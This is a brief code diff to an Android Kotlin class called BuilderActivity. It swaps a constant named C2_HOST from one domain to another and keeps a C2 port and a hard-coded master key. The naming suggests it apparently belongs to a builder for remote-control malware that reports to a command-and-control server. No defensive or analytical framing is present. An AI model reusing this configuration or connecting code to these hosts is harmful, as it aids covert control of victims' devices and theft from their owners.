@@ -25,7 +25,7 @@ import java.net.URL
 
 class BuilderActivity : Activity() {
 
-    private val C2_HOST    = "godseye.spcfy.eu"
+    private val C2_HOST    = "de29.spaceify.eu"
     private val C2_PORT    = 26720
     private val MASTER_KEY = "GODSEYE-ADMIN-2026"
 
